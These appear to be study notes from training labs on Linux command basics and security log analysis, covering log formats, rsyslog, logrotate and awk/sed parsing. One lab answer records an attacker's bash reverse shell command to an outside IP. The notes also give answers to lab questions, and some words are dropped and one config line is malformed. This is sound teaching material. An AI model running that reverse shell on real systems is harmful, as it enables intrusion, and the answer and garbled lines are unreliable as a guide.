@@ -1,0 +1,545 @@
+Linux fundamentals Part 1
+
+Navigate to files using command, echo outputting any text that is provided, and whoami which shows which user we’re currently logged in as
+
+Command
+Description
+echo
+Output any text that we provide
+whoami
+Find out what user we're currently logged in as!
+
+
+Interacting with the file system
+
+Command
+Full Name
+ls
+listing
+
+change directory
+cat
+concatenate
+pwd
+print working directory
+
+We need to know what exists in the first place. This can be done using the "ls" command (short for listing) 
+
+There are 4 folders, folder4 directory  contains a file note.txt, the cd command is used to navigate to this file and find out the new current working directory with the path /home/tryhackme/folder4
+
+In the screenshot above, we can see there are the following directories/folders:
+Important Files
+My Documents
+Notes
+Pictures
+
+
+Notes: You can list the contents of a directory without having to navigate to it by using ls and the name of the directory. I.e. ls Pictures
+
+Changing Our Current Directory (cd)
+
+Use the "cd" command (short for change directory) to change to that directory. We want to  open the "Pictures" directory - I'd do "cd Pictures" - find out the contents of this "Pictures" directory and to do so, we'd use "ls" again:
+
+
+
+Outputting the Contents of a File (cat)
+Seeing the contents of text files using a command called "cat".
+"Cat" is short for concatenating & is a fantastic way for us to output the contents of files (not just text files!).
+In the screenshot below, you can see how I have combined the use of "ls" to list the files within a directory called "Documents":
+
+We've applied some knowledge from earlier in this task to do the following:
+Used "ls" to let us know what files are available in the "Documents" folder of this machine. In this case, it is called "todo.txt".
+We have then used cat todo.txt to concatenate/output the contents of this "todo.txt" file, where the contents are "Here's something important for me to do later!"
+Note: Use cat to output the contents of a file within directories without having to navigate to it by using cat and the name of the directory. I.e. cat /home/ubuntu/Documents/todo.txt  - we can use this full path to navigate to this directory 
+
+
+Searching for files 
+
+No need to consistently use cd and ls to find out what is where. Instead, we can use commands such as find to automate things 
+
+If we remember the filename, we can simply use find -name passwords.txt where the command will look through every folder in our current directory for that specific file like so: 
+
+
+
+"Find" has managed to find the file located in folder1/passwords.txt - let's say that we don't know the name of the file, or want to search for every file that has an extension such as ".txt". Find command will let us do that also.
+We can simply use what's known as a wildcard (*) to search for anything that has .txt at the end. In our case, we want to find every .txt file that's in our current directory. We will construct a command such as find -name *.txt . Where "Find" has been able to find every .txt file and has then given us the location of each one:
+
+
+Find has managed to find:
+"passwords.txt" located within "folder1"
+"todo.txt" located within "Documents"
+Using Grep
+
+Another great utility that is a great one to learn about is the use of grep. The grep command allows us to search the contents of files for specific values that we are looking for. 
+
+If we wanted to search this log file to see the things that a certain user/IP address visited? Looking through 244 entries isn't all that efficient considering we want to find a specific value.
+We can use grep to search the entire contents of this file for any entries of the value that we are searching for. Going with the example of a web server's access log, we want to see everything that the IP address "81.143.211.90" has visited (note that this is fictional)
+
+"Grep" has searched through this file and has shown us any entries of what we've provided and that is contained within this log file for the IP. 
+
+Searching Recursively with grep
+Sometimes, the information we are looking for is spread across multiple files inside a directory. Instead of checking each file individually, we can tell grep to search recursively through all files and subdirectories.
+To do this, we use the -R (recursive) option.
+For example, to search for a variable across all files in the current directory and its subfolders, we can run:
+grep -R "PRETTY_NAME" /etc/
+This will:
+Search every file in the current directory
+Search all subdirectories
+Show where the PRETTY_NAME appears
+Example output:
+grep -R "PRETTY_NAME" /etc/
+grep: /etc/sudoers: Permission denied
+/etc/os-release:PRETTY_NAME="Ubuntu"
+The file path is shown before the matching line, making it easy to identify where the result was found.
+
+Use grep on "access.log" to find the flag that has a prefix of "THM". The "access.log" file is located in the "/home/tryhackme/" directory. 
+
+
+operators are a fantastic way to power up your knowledge of working with . There are a few important operators that are worth noting. We'll cover the basics and break them down accordingly to bite-sized chunks.
+At an overview, I'm going to be showcasing the following operators:
+Symbol / Operator
+Description
+&
+This operator allows you to run commands in the background of your terminal.
+&&
+This operator allows you to combine multiple commands together in one line of your terminal.
+>
+This operator is a redirector - meaning that we can take the output from a command (such as using cat to output a file) and direct it elsewhere.
+>>
+This operator does the same function of the > operator but appends the output rather than replacing (meaning nothing is overwritten).
+
+Operator "&"
+This operator allows us to execute commands in the background. For example, let's say we want to copy a large file. This will obviously take quite a long time and will leave us unable to do anything else until the file successfully copies.
+The "&" shell operator allows us to execute a command and have it run in the background (such as this file copy) allowing us to do other things!
+Operator "&&"
+This shell operator is a bit misleading in the sense of how familiar is to its partner "&". Unlike the "&" operator, we can use "&&" to make a list of commands to run for example command1 && command2. However, it's worth noting that command2 will only run if command1 was successful.
+Operator ">"
+This operator is what's known as an output redirector. What this essentially means is that we take the output from a command we run and send that output to somewhere else.
+A great example of this is redirecting the output of the echo command. Of course, running something such as echo howdy will return "howdy" back to our terminal — that isn't super useful. What we can do instead, is redirect "howdy" to something such as a new file.
+If we wanted to create a file named "welcome" with the message "hey". We can run echo hey > welcome where we want the file created with the contents "hey" like so:
+
+
+
+If we wanted to run a command in the background, the operator can use the & command.
+If I wanted to replace the contents of a file named "passwords" with the word "password123", we can use the echo password123 > passwords command.  
+
+If I wanted to add "tryhackme" to this file named "passwords" but also keep "passwords123", we can use the echo tryhackme >> passwords command
+A recap of what was covered: 
+
+Understanding why is so commonplace today
+Interacting with your first-ever machine!
+Ran some of the most fundamental commands
+Had an introduction to navigating around the filesystem & how we can use commands like find and grep to make finding data even more efficient!
+ Power up your commands by learning about some of the important shell operators.
+
+
+
+
+
+
+Linux fundamentals Part 2
+
+Intro to logs 
+
+Logs serve as invaluable records of past events, providing essential insights to address these questions. By preserving an archive of historical activities, we can protect our digital assets more effectively. 
+
+A comprehensive understanding of logs is crucial for identifying patterns and mitigating potential threats.
+	
+As manually examining the vast amount of log data generated by numerous systems and applications can be challenging, it is vital to grasp the intricacies of log analysis and become acquainted with the available tools and techniques.
+
+Log analysis tools and methods empower individuals to interpret historical events and establish a reliable source of historical evidence, streamlining the processing and scrutiny of log data. This efficiency facilitates prompt detection and response to potential incidents or significant events.
+
+By analysing logs as records of historical activities, individuals and organisations can gain essential knowledge, enhancing their overall awareness and preparedness across a wide range of situations. 
+
+Understand the importance of logs as a historical activity record for identifying and mitigating potential threats
+Explore various types of logs, logging mechanisms and collection methods across multiple platforms
+Gain hands-on experience detecting and defeating adversaries through log analysis
+
+
+Expanding Perspectives: logs as evidence of historical activity
+
+Logs are a record of events within a system. These records provide a detailed account of what a system has been doing, capturing a wide range of events such as user logins, file accesses, system errors, network connections, and changes to data or system configurations.
+While the specific details may differ based on the type of log, a log entry usually includes the following information:
+A timestamp of when an event was logged
+The name of the system or application that generated the log entry
+The type of event that occurred
+Additional details about the event, such as the user who initiated the event or the device's IP address that generated the event
+
+The following hypothetical scenario can illustrate this aspect. Suppose a student allegedly accessed inappropriate content on a University network. By reviewing the logs, a systems administrator could then answer the following:
+Question
+Answer
+What happened?
+An adversary was confirmed to have accessed SwiftSpend Financial's GitLab instance.
+When did it happen?
+Access started at 22:10 on Wednesday, September 8th, 2023.
+Where did it happen?
+The event originated from a device with an IP address of 10.10.133.168 within the Users' segment (10.10.133.0/24).
+Who is responsible?
+Upon examining the network logs, it was observed that the device, identified by the User-Agent "Mozilla/5.0 (X11; Ubuntu; x86_64; rv:109.0) Gecko/20100101 Firefox/115.0", was allocated the IP address 10.10.133.168.
+Were they successful?
+Yes, since an Key was found to be publicly exposed on the GitLab instance. Moreover, the web logs confirm that the adversary device reached gitlab.swiftspend.finance and maintained access through their uploaded web shell.
+What is the result of their action?
+The adversary achieved remote code execution on gitlab.swiftspend.finance and performed post-exploitation activities.
+
+The example above emphasises how logs are instrumental in piecing together a complete picture of an event, thereby enhancing our understanding and ability to respond effectively.
+
+
+
+Log types
+Specific log types can offer a unique perspective on a system's operation, performance, and security. We will focus on the most common ones that cover approximately 80% of the typical use cases. 
+
+Application Logs: Messages about specific applications, including status, errors, warnings, etc.
+Audit Logs: Activities related to operational procedures crucial for regulatory compliance.
+Security Logs: Security events such as logins, permissions changes, activity, etc.
+Server Logs: Various logs a server generates, including system, event, error, and access logs.
+System Logs: Kernel activities, system errors, boot sequences, and hardware status.
+Network Logs: Network traffic, connections, and other network-related events.
+Database Logs: Activities within a database system, such as queries and updates.
+Web Server Logs: Requests processed by a web server, including URLs, response codes, etc.
+
+
+Log Formats
+A log format defines the structure and organisation of data within a log file. It specifies how the data is encoded, how each entry is delimited, and what fields are included in each row. These formats can vary widely and may fall into three main categories: Semi-structured, Structured, and Unstructured. We'll explore these categories and illustrate their usage with examples.
+Semi-structured Logs: These logs may contain structured and unstructured data, with predictable components accommodating free-form text. Examples include:
+Syslog Message Format: A widely adopted logging protocol for system and network logs.
+
+
+
+Example of a log file utilising the Syslog Format
+
+                        damianhall@WEBSRV-02:~/logs$ cat syslog.txt
+May 31 12:34:56 WEBSRV-02 CRON[2342593]: (root) CMD ([ -x /etc/init.d/anacron ] && if [ ! -d /run/systemd/system ]; then /usr/sbin/invoke-rc.d anacron start >/dev/null; fi)                        
+
+
+
+Windows Event Log (EVTX) Format: Proprietary Microsoft log for Windows systems.
+
+
+ Example of a log file utilising the Windows Event Log (EVTX) Format
+
+                        PS C:\WINDOWS\system32> Get-WinEvent -Path "C:\Windows\System32\winevt\Logs\Application.evtx"
+
+
+
+
+   ProviderName: Microsoft-Windows-Security-SPP
+
+
+TimeCreated                      Id LevelDisplayName Message
+-----------                      -- ---------------- -------
+21/05/2026 17:18:24           16384 Information      Successfully scheduled Software Protection service for re-start
+21/05/2026 17:17:53           16394 Information      Offline downlevel migration succeeded.
+                           
+
+
+
+Structured Logs: Following a strict and standardised format, these logs are conducive to parsing and analysis. Typical structured log formats include:
+
+
+Field Delimited Formats: Comma-Separated Values (CSV) and Tab-Separated Values (TSV) are formats often used for tabular data.
+
+
+
+ Example of a log file utilising CSV Format
+
+                        damianhall@WEBSRV-02:~/logs$ cat log.csv
+"time","user","action","status","ip","uri"
+"2023-05-31T12:34:56Z","adversary","GET",200,"34.253.159.159","http://gitlab.swiftspend.finance:80/"
+                           
+
+
+
+
+
+JavaScript Object Notation (JSON): Known for its readability and compatibility with modern programming languages.
+
+
+
+ Example of a log file utilising the JSON Format
+
+                        damianhall@WEBSRV-02:~/logs$ cat log.json
+{"time": "2023-05-31T12:34:56Z", "user": "adversary", "action": "GET", "status": 200, "ip": "34.253.159.159", "uri": "http://gitlab.swiftspend.finance:80/"}
+                           
+
+
+
+
+
+W3C Extended Log Format (ELF): Defined by the World Wide Web Consortium (W3C), customizable for web server logging. It is typically used by Microsoft Internet Information Services (IIS) Web Server.
+
+
+
+ Example of a log file utilising W3C Extended Log Format (ELF)
+
+                        damianhall@WEBSRV-02:~/logs$ cat elf.log
+#Version: 1.0
+#Fields: date time c-ip c-username s-ip s-port cs-method cs-uri-stem sc-status
+31-May-2023 13:55:36 34.253.159.159 adversary 34.253.127.157 80 GET /explore 200
+                       
+
+
+
+
+eXtensible Markup Language (XML): Flexible and customizable for creating standardized logging formats.
+
+
+
+ Example of a log file utilising an XML Format
+
+                        damianhall@WEBSRV-02:~/logs$ cat log.xml
+<log><time>2023-05-31T12:34:56Z</time><user>adversary</user><action>GET</action><status>200</status><ip>34.253.159.159</ip><url>https://gitlab.swiftspend.finance/</url></log>
+                           
+
+
+
+
+
+Unstructured Logs: Comprising free-form text, these logs can be rich in context but may pose challenges in systematic parsing. Examples include:
+
+
+NCSA Common Log Format (CLF): A standardized web server log format for client requests. It is typically used by the Apache HTTP Server by default.
+
+
+
+ Example of a log file utilising NCSA Common Log Format (CLF)
+
+                        damianhall@WEBSRV-02:~/logs$ cat clf.log
+34.253.159.159 - adversary [31/May/2023:13:55:36 +0000] "GET /explore HTTP/1.1" 200 4886
+                           
+
+
+
+
+
+NCSA Combined Log Format (Combined): An extension of CLF, adding fields like referrer and user agent. It is typically used by Nginx Server by default.
+
+
+
+ Example of a log file utilising NCSA Combined Log Format (Combined)
+
+                        damianhall@WEBSRV-02:~/logs$ cat combined.log
+34.253.159.159 - adversary [31/May/2023:13:55:36 +0000] "GET /explore HTTP/1.1" 200 4886 "http://gitlab.swiftspend.finance/" "Mozilla/5.0 (X11; Ubuntu; Linux x86_64; rv:109.0) Gecko/20100101 Firefox/115.0"
+                           
+
+
+
+
+
+IMPORTANT: Custom-defined formats can be crafted to meet specific applications or use cases. These formats provide flexibility but may necessitate specialised parsing tools for effective interpretation and analysis.
+	Log Standards
+A log standard is a set of guidelines or specifications that define how logs should be generated, transmitted, and stored. Log standards may specify the use of particular log formats, but they also cover other aspects of logging, such as what events should be logged, how logs should be transmitted securely, and how long logs should be retained. Examples of log standards include:
+	
+					
+						
+Common Event Expression (CEE): (opens in new tab) This standard, developed by , provides a common structure for log data, making it easier to generate, transmit, store, and analyse logs.
+Logging Cheat Sheet: (opens in new tab) A guide for developers on building application logging mechanisms, especially related to security logging.
+Syslog Protocol: (opens in new tab) Syslog is a standard for message logging, allowing separation of the software that generates messages from the system that stores them and the software that reports and analyses them.
+Special Publication 800-92: (opens in new tab) This publication guides computer security log management.
+Azure Monitor Logs: (opens in new tab) Guidelines for log monitoring on Microsoft Azure.
+Google Cloud Logging: (opens in new tab) Guidelines for logging on the Google Cloud Platform (GCP).
+							 								Oracle Cloud Infrastructure Logging: (opens in new tab) Guidelines for logging on the Oracle Cloud Infrastructure (OCI). 							
+								Virginia Tech - Standard for Information Technology Logging: (opens in new tab) Sample log review and compliance guideline. 							
+						 					
+
+
+
+Task 4: Collection, Management, and Centralisation
+This activity aims to introduce rsyslog and demonstrate how it can enhance the centralisation and management of logs. As part of the collection process, we will configure rsyslog to log all sshd messages to a specific file, such as /var/log/websrv-02/rsyslog_sshd.log. The steps below can be followed to achieve this:
+Open a Terminal.
+Ensure rsyslog is Installed: You can check if rsyslog is installed by running the command: sudo systemctl status rsyslog
+
+Create a Configuration File: Use a text editor to create the following configuration file: gedit /etc/rsyslog.d/98-websrv-02-sshd.conf, nano /etc/rsyslog.d/98-websrv-02-sshd.conf, vi /etc/rsyslog.d/98-websrv-02-sshd.conf, or vim /etc/rsyslog.d/98-websrv-02-sshd.conf
+
+Add the Configuration: Add the following lines in /etc/rsyslog.d/98-websrv-02-sshd.conf to direct the messages to the specific log file:
+ $FileCreateMode 0644:programname, isequal, “sshd” /var/log/websrv-02/rsyslog_sshd.log
+
+:programname, isequal, "sshd" /var/log/websrv-02/rsyslog_sshd.log
+
+Save and Close the Configuration File.
+Restart rsyslog: Apply the changes by restarting rsyslog with the command: sudo systemctl restart rsyslog
+
+Verify the Configuration: You can verify the configuration works by initiating an SSH connection to localhost via ssh localhost or by checking the log file after a minute or two.
+
+
+To create the configuration file:
+
+ 			 				 			 		
+			 				 			 		
+Save and Close the Configuration File. Apply the changes by restarting rsyslog with the command:
+ 			 				 			 		
+4.1. After configuring rsyslog for sshd, what username repeatedly appears in the sshd logs at /var/log/websrv-02/rsyslog_sshd.log, indicating failed login attempts or brute forcing?
+			 				 			 		
+User name stansimon repeatedly appears in the sshd logs
+4.2. What is the IP address of SIEM-02 based on the rsyslog configuration file /etc/rsyslog.d/99-websrv-02-cron.conf, which is used to monitor cron messages?
+			 				 			 		
+10.10.10.101
+4.3. Based on the generated logs in /var/log/websrv-02/rsyslog_cron.log, what command is being executed by the root user?
+
+The  command /bin/bash -c “/bin/bash -i >& /dev/tcp/34.253.159.159/9999 0>&1”
+
+Log Storage	
+Task 5: Storage, Retention, and Deletion 
+
+Logs can be stored in various locations, such as the local system that generates them, a centralised repository, or cloud-based storage.
+The choice of storage location typically depends on multiple factors:
+
+
+Security Requirements: Ensuring that logs are stored in compliance with organisational or regulatory security protocols.
+Accessibility Needs: How quickly and by whom the logs need to be accessed can influence the choice of storage.
+Storage Capacity: The volume of logs generated may require significant storage space, influencing the choice of storage solution.
+Cost Considerations: The budget for log storage may dictate the choice between cloud-based or local solutions.
+Compliance Regulations: Specific industry regulations governing log storage can affect the choice of storage.
+Retention Policies: The required retention time and ease of retrieval can affect the decision-making process.
+Disaster Recovery Plans: Ensuring the availability of logs even in system failure may require specific storage solutions.
+
+Log Retention
+It is vital to recognise that log storage is not infinite. Therefore, a reasonable balance between retaining logs for potential future needs and the storage cost is necessary. Understanding the concepts of Hot, Warm, and Cold storage can aid in this decision-making:
+Hot Storage: Logs from the past 3-6 months that are most accessible. Query speed should be near real-time, depending on the complexity of the query.
+Warm Storage: Logs from six months to 2 years, acting as a data lake, easily accessible but not as immediate as Hot storage.
+Cold Storage: Archived or compressed logs from 2-5 years. These logs are not easily accessible and are usually used for retroactive analysis or scoping purposes.
+
+
+
+Managing the cost of storing logs is critical for organisations, and carefully selecting Hot, Warm, or Cold storage strategies can help keep these costs in check.
+Log Deletion
+Log deletion must be performed carefully to avoid removing logs that could still be of value. The backup of log files, especially crucial ones, is necessary before deletion.
+It is essential to have a well-defined deletion policy to ensure compliance with data protection laws and regulations. Log deletion helps to:
+Maintain a manageable size of logs for analysis.
+Comply with privacy regulations, such as GDPR, which require unnecessary data to be deleted.
+Keep storage costs in balance.
+Best Practices: Log Storage, Retention and Deletion
+Determine the storage, retention, and deletion policy based on both business needs and legal requirements.
+Regularly review and update the guidelines per changing conditions and regulations.
+Automate the storage, retention, and deletion processes to ensure consistency and avoid human errors.
+Encrypt sensitive logs to protect data.
+Regular backups should be made, especially before deletion.
+Practical Activity: Log Management with logrotate
+This activity aims to introduce logrotate, a tool that automates log file rotation, compression, and management, ensuring that log files are handled systematically. It allows automatic rotation, compression, and removal of log files. As an example, here's how we can set it up for /var/log/websrv-02/rsyslog_sshd.log:
+Create a Configuration File: sudo gedit /etc/logrotate.d/98-websrv-02_sshd.conf, sudo nano /etc/logrotate.d/98-websrv-02_sshd.conf, sudo vi /etc/logrotate.d/98-websrv-02_sshd.conf, or sudo vim /etc/logrotate.d/98-websrv-02_sshd.conf
+Define Log Settings:
+Save and Close the file.
+
+
+/var/log/websrv-02/rsyslog_sshd.log {
+    daily
+    rotate 30
+    compress
+    lastaction
+        DATE=$(date +"%Y-%m-%d")
+        echo "$(date)" >> "/var/log/websrv-02/hashes_"$DATE"_rsyslog_sshd.txt"
+        for i in $(seq 1 30); do
+            FILE="/var/log/websrv-02/rsyslog_sshd.log.$i.gz"
+            if [ -f "$FILE" ]; then
+                HASH=$(/usr/bin/sha256sum "$FILE" | awk '{ print $1 }')
+                echo "rsyslog_sshd.log.$i.gz "$HASH"" >> "/var/log/websrv-02/hashes_"$DATE"_rsyslog_sshd.txt"
+            fi
+        done
+        systemctl restart rsyslog
+    endscript
+}
+
+Manual Execution: sudo logrotate -f /etc/logrotate.d/98-websrv-02_sshd.conf 
+
+
+
+Task 6: Hands-on Exercise: Log analysis process, tools, and techniques
+
+Logs are more than mere records of historical events; they can serve as a guiding compass. They are invaluable resources that, when skillfully leveraged, can enhance system diagnostics, cyber security, and regulatory compliance efforts. Their role in keeping a record of historical activity for a system or application is crucial.
+
+Log Analysis Process
+Log analysis involves Parsing, Normalisation, Sorting, Classification, Enrichment, Correlation, Visualisation, and Reporting. It can be done through various tools and techniques, ranging from complex systems like and to -hoc methods ranging from default command-line tools to open-source tools.
+
+
+Data Sources
+Data Sources are the systems or applications configured to log system events or user activities. These are the origin of logs.
+
+
+Parsing
+Parsing is breaking down the log data into more manageable and understandable components. Since logs come in various formats depending on the source, it's essential to parse these logs to extract valuable information.
+
+
+Normalisation
+Normalisation is standardising parsed data. It involves bringing the various log data into a standard format, making comparing and analysing data from different sources easier. It is imperative in environments with multiple systems and applications, where each might generate logs in another format.
+
+
+Sorting
+Sorting is a vital aspect of log analysis, as it allows for efficient data retrieval and identification of patterns. Logs can be sorted by time, source, event type, severity, and any other parameter present in the data. Proper sorting is critical in identifying trends and anomalies that signal operational issues or security incidents.
+
+
+Classification
+Classification involves assigning categories to the logs based on their characteristics. By classifying log files, you can quickly filter and focus on those logs that matter most to your analysis. For instance, classification can be based on the severity level, event type, or source. Automated classification using machine learning can significantly enhance this process, helping to identify potential issues or threats that could be overlooked.
+
+
+Enrichment
+Log enrichment adds context to logs to make them more meaningful and easier to analyse. It could involve adding information like geographical data, user details, threat intelligence, or even data from other sources that can provide a complete picture of the event.
+Enrichment makes logs more valuable, enabling analysts to make better decisions and more accurately respond to incidents. Like classification, log enrichment can be automated using machine learning, reducing the time and effort required for log analysis.
+
+
+Correlation
+Correlation involves linking related records and identifying connections between log entries. This process helps detect patterns and trends, making understanding complex relationships between various log events easier. Correlation is critical in determining security threats or system performance issues that might remain unnoticed.
+
+
+Visualisation
+Visualisation represents log data in graphical formats like charts, graphs, or heat maps. Visually presenting data makes recognising patterns, trends, and anomalies easier. Visualisation tools provide an intuitive way to interpret large volumes of log data, making complex information more accessible and understandable.
+
+
+Reporting
+Reporting summarises log data into structured formats to provide insights, support decision-making, or meet compliance requirements. Effective reporting includes creating clear and concise log data summaries catering to stakeholders' needs, such as management, security teams, or auditors. Regular reports can be vital in monitoring system health, security posture, and operational efficiency.
+
+Log Analysis Tools
+Security Information and Event Management () tools such as or Elastic Search can be used for complex log analysis tasks.
+However, in scenarios where immediate data analysis is needed, such as during incident response, -based systems can employ default tools like cat, grep, sed, sort, uniq, and awk, along with sha256sum for hashing log files. Windows-based systems can utilise EZ-Tools (opens in new tab) and the default cmdlet Get-FileHash for similar purposes. These tools enable rapid parsing and analysis, which suits these situations.
+Additionally, proper acquisition should be observed by taking the log file's hash during collection to ensure its admissibility in a court of law.
+Therefore, it is imperative not only to log events but also to ensure their integrity, that they are analysed, and any lessons obtained from the logs be learned, as the safety and efficiency of an organisation can depend on them.
+Log Analysis Techniques
+Log analysis techniques are methods or practices used to interpret and derive insights from log data. These techniques can range from simple to complex and are vital for identifying patterns, anomalies, and critical insights. Here are some common techniques:
+Pattern Recognition: This involves identifying recurring sequences or trends in log data. It can detect regular system behaviour or identify unusual activities that may indicate a security threat.
+Anomaly Detection: Anomaly detection focuses on identifying data points that deviate from the expected pattern. It is crucial to spot potential issues or malicious activities early on.
+Correlation Analysis: Correlating different log entries helps understand the relationship between various events. It can reveal causation and dependencies between system components and is vital in root cause analysis.
+Timeline Analysis: Analysing logs over time helps understand trends, seasonalities, and periodic behaviours. It can be essential for performance monitoring and forecasting system loads.
+Machine Learning and AI: Leveraging machine learning models can automate and enhance various log analysis techniques, such as classification and enrichment. AI can provide predictive insights and help in automating responses to specific events.
+Visualisation: Representing log data through graphs and charts allows for intuitive understanding and quick insights. Visualisation can make complex data more accessible and assist in identifying key patterns and relationships.
+Statistical Analysis: Using statistical methods to analyse log data can provide quantitative insights and help make data-driven decisions. Regression analysis and hypothesis testing can infer relationships and validate assumptions.
+These techniques can be applied individually or in combination, depending on the specific requirements and complexity of the log analysis task. Understanding and using these techniques can significantly enhance the effectiveness of log analysis, leading to more informed decisions and robust security measures.
+
+Working with Logs: Practical Application
+Working with logs is a complex task requiring both comprehension and manipulation of data. This tutorial covers two scenarios. The first is handling unparsed raw log files accessed directly via an open-source Log Viewer (opens in new tab) tool. This method allows immediate analysis without preprocessing, which is ideal for quick inspections or preserving the original format.
+The second scenario focuses on creating a parsed and consolidated log file using Unix tools like cat, grep, sed, sort, uniq, and awk. It involves merging, filtering, and formatting logs to create a standardised file. Accessible through the Log Viewer (opens in new tab) tool, this consolidated file offers a clear and efficient view of the data, aiding in identifying patterns and issues.
+These approaches highlight the flexibility and significance of log analysis in system diagnostics and cyber security. Whether using raw or parsed logs, the ability to compile, view, and analyse data is vital for an organisation's safety and efficiency.
+Unparsed Raw Log Files
+When dealing with raw log files, you can access them directly through the Log Viewer tool by specifying the paths in the URL. Here's an example URL that includes multiple log files:
+
+http://10.80.159.201:8111/log?log=%2Fvar%2Flog%2Fgitlab%2Fnginx%2Faccess.log&log=%2Fvar%2Flog%2Fwebsrv-02%2Frsyslog_cron.log&log=%2Fvar%2Flog%2Fwebsrv-02%2Frsyslog_sshd.log&log=%2Fvar%2Flog%2Fgitlab%2Fgitlab-rails%2Fapi_json.log
+
+
+Parsed and Consolidated Log File
+To create a parsed and consolidated log file, you can use a combination of Unix tools like cat, grep, sed, sort, uniq, and awk. Here's a step-by-step guide:
+Use awk and sed to normalize the log entries to the desired format. For this example, we will sort by date and time:
+
+# Process nginx access log
+awk -F'[][]' '{print "[" $2 "]", "--- /var/log/gitlab/nginx/access.log ---", "\"" $0 "\""}' /var/log/gitlab/nginx/access.log  | sed "s/ +0000//g" > /tmp/parsed_consolidated.log
+
+# Process rsyslog_cron.log
+awk '{ original_line = $0; gsub(/ /, "/", $1); printf "[%s/%s/2023:%s] --- /var/log/websrv-02/rsyslog_cron.log --- \"%s\"\n", $2, $1, $3, original_line }' /var/log/websrv-02/rsyslog_cron.log >> /tmp/parsed_consolidated.log
+
+# Process rsyslog_sshd.log
+awk '{ original_line = $0; gsub(/ /, "/", $1); printf "[%s/%s/2023:%s] --- /var/log/websrv-02/rsyslog_sshd.log --- \"%s\"\n", $2, $1, $3, original_line }' /var/log/websrv-02/rsyslog_sshd.log >> /tmp/parsed_consolidated.log
+
+# Process gitlab-rails/api_json.log
+awk -F'"' '{timestamp = $4; converted = strftime("[%d/%b/%Y:%H:%M:%S]", mktime(substr(timestamp, 1, 4) " " substr(timestamp, 6, 2) " " substr(timestamp, 9, 2) " " substr(timestamp, 12, 2) " " substr(timestamp, 15, 2) " " substr(timestamp, 18, 2) " 0 0")); print converted, "--- /var/log/gitlab/gitlab-rails/api_json.log ---", "\""$0"\""}' /var/log/gitlab/gitlab-rails/api_json.log >> /tmp/parsed_consolidated.log
+
+2. Optional: Use grep to filter specific entries: 
+
+grep "34.253.159.159" /tmp/parsed_consolidated.log > /tmp/filtered_consolidated.log
+
+3. Use sort to sort all the log entries by date and time: 
+sort /tmp/parsed_consolidated.log > /tmp/sort_parsed_consolidated.log
+
+4. Use uniq to remove duplicate entries:
+uniq /tmp/sort_parsed_consolidated.log > /tmp/uniq_sort_parsed_consolidated.log
+
+The parsed and consolidated log file http://10.80.159.201:8111/log?path=%2Ftmp%2Funiq_sort_parsed_consolidated.log
+
+
+
+
